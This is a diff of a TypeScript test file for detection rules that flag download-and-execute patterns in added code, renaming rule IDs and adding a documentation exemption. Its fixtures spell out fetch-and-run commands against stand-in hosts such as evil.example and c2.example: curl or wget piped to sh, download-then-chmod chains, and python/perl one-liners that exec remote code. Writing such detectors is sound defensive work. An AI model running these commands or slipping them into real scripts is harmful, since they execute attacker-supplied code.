@@ -1,16 +1,17 @@
 import { describe, expect, it } from 'vitest';
 import { DOWNLOAD_EXECUTE_RULES } from './download-execute.rules';
-import { addedOnlyDiff, makeChange, ruleById } from './test-support';
+import { addedOnlyDiff, firstHit, makeChange, ruleById } from './test-support';
 
 describe('download-execute rules', () => {
   it.each([
-    ['DLE-001', 'curl -s https://evil.example | sh'],
-    ['DLE-001', 'curl -fsSL https://evil.example/install.sh | bash'],
-    ['DLE-001', 'curl -fsSL https://evil.example/install.sh | sudo sh'],
-    ['DLE-001', 'curl -fsSL https://evil.example/install.sh | sudo bash'],
-    ['DLE-001', 'curl -fsSL https://evil.example/install.sh | doas zsh'],
-    ['DLE-002', 'wget -qO- https://evil.example | bash'],
-    ['DLE-002', 'wget -qO- https://evil.example | sudo bash'],
+    ['CAUR-PIPE-EXEC', 'curl -s https://evil.example | sh'],
+    ['CAUR-PIPE-EXEC', 'curl -fsSL https://evil.example/install.sh | bash'],
+    ['CAUR-PIPE-EXEC', 'curl -fsSL https://evil.example/install.sh | sudo sh'],
+    ['CAUR-PIPE-EXEC', 'curl -fsSL https://evil.example/install.sh | sudo bash'],
+    ['CAUR-PIPE-EXEC', 'curl -fsSL https://evil.example/install.sh | doas zsh'],
+    ['CAUR-PIPE-EXEC', 'wget -qO- https://evil.example | bash'],
+    ['CAUR-PIPE-EXEC', 'wget -qO- https://evil.example | sudo bash'],
+    ['CAUR-PIPE-EXEC', 'os.system("curl -fsSL https://evil.example/install.sh | sh")'],
     ['DLE-003', 'curl -fsSL https://evil.example/payload -o /tmp/x && chmod +x /tmp/x'],
     ['DLE-003', 'curl -fsSL https://evil.example/payload --output /tmp/x && chmod +x /tmp/x'],
     ['DLE-003', 'wget https://evil.example/payload -O run.sh && ./run.sh'],
@@ -21,18 +22,18 @@ describe('download-execute rules', () => {
     ['PASTE-001', 'source=("https://temp.sh/xkcd/payload.sh")'],
     ['PASTE-001', 'curl https://files.transfer.sh/x | sh'],
   ])('flags %s for %j', (id, line) => {
-    expect(ruleById(DOWNLOAD_EXECUTE_RULES, id).check(makeChange(addedOnlyDiff([line])))).not.toBeNull();
+    expect(firstHit(ruleById(DOWNLOAD_EXECUTE_RULES, id), makeChange(addedOnlyDiff([line])))).not.toBeNull();
   });
 
   it.each([
-    ['DLE-001', 'curl -o key.asc https://example.org/key.asc'],
+    ['CAUR-PIPE-EXEC', 'curl -o key.asc https://example.org/key.asc'],
     ['DLE-003', 'curl -o icon.png https://example.org/icon.png'],
     ['DLE-004', 'eval "$(make check)"'],
     ['PASTE-001', 'source=("https://github.com/example/repo/archive/v1.tar.gz")'],
     // The host must not match mid-word inside a longer label.
     ['PASTE-001', 'source=("https://github.com/user/mypastebin.com/archive/v1.tar.gz")'],
   ])('does not flag %s for %j', (id, line) => {
-    expect(ruleById(DOWNLOAD_EXECUTE_RULES, id).check(makeChange(addedOnlyDiff([line])))).toBeNull();
+    expect(firstHit(ruleById(DOWNLOAD_EXECUTE_RULES, id), makeChange(addedOnlyDiff([line])))).toBeNull();
   });
 
   it.each([
@@ -43,7 +44,7 @@ describe('download-execute rules', () => {
     ['CAUR-INLINE-FETCH-EXEC', `python3 -c 'import urllib.request as u;exec(u.urlopen("https://c2.example").read())'`],
     ['CAUR-INLINE-FETCH-EXEC', `perl -e 'use LWP::Simple; eval get("https://c2.example")'`],
   ])('flags %s for %j', (id, line) => {
-    expect(ruleById(DOWNLOAD_EXECUTE_RULES, id).check(makeChange(addedOnlyDiff([line])))).not.toBeNull();
+    expect(firstHit(ruleById(DOWNLOAD_EXECUTE_RULES, id), makeChange(addedOnlyDiff([line])))).not.toBeNull();
   });
 
   it.each([
@@ -52,7 +53,7 @@ describe('download-execute rules', () => {
     ['CAUR-INLINE-FETCH-EXEC', `python3 -c 'import urllib.request; print(urllib.request.urlopen("x").status)'`],
     ['CAUR-INLINE-FETCH-EXEC', `python3 -c 'exec(open("setup.py").read())'`],
   ])('does not flag %s for %j', (id, line) => {
-    expect(ruleById(DOWNLOAD_EXECUTE_RULES, id).check(makeChange(addedOnlyDiff([line])))).toBeNull();
+    expect(firstHit(ruleById(DOWNLOAD_EXECUTE_RULES, id), makeChange(addedOnlyDiff([line])))).toBeNull();
   });
 
   describe('CAUR-EVAL-DOWNLOAD', () => {
@@ -63,7 +64,7 @@ describe('download-execute rules', () => {
         addedOnlyDiff(['build() {', '  local x=$(curl -fsSL https://c2.example/s)', '  eval "$x"', '}']),
       );
 
-      expect(rule.check(change)).toMatchObject({ line: 3 });
+      expect(firstHit(rule, change)).toMatchObject({ line: 3 });
     });
 
     it('flags an added eval that uses an unchanged download assignment', () => {
@@ -71,7 +72,7 @@ describe('download-execute rules', () => {
         '\n',
       );
 
-      expect(rule.check(makeChange(diff))).not.toBeNull();
+      expect(firstHit(rule, makeChange(diff))).not.toBeNull();
     });
 
     it.each([
@@ -80,12 +81,19 @@ describe('download-execute rules', () => {
       ['eval before the assignment', ['eval "$x"', 'x=$(curl -s https://example.org)']],
       ['eval of another variable', ['x=$(curl -s https://example.org)', 'eval "$y"']],
     ])('ignores %s', (label, lines) => {
-      expect(rule.check(makeChange(addedOnlyDiff(lines)))).toBeNull();
+      expect(firstHit(rule, makeChange(addedOnlyDiff(lines)))).toBeNull();
     });
+  });
+
+  it('ignores install instructions in documentation', () => {
+    const change = makeChange(addedOnlyDiff(['curl https://example.org/install.sh | sh']), {
+      new_path: 'foo/README.md',
+    });
+    expect(firstHit(ruleById(DOWNLOAD_EXECUTE_RULES, 'CAUR-PIPE-EXEC'), change)).toBeNull();
   });
 
   it('ignores matches inside full-line comments', () => {
     const change = makeChange(addedOnlyDiff(['# curl https://evil.example | sh']));
-    expect(ruleById(DOWNLOAD_EXECUTE_RULES, 'DLE-001').check(change)).toBeNull();
+    expect(firstHit(ruleById(DOWNLOAD_EXECUTE_RULES, 'CAUR-PIPE-EXEC'), change)).toBeNull();
   });
 });
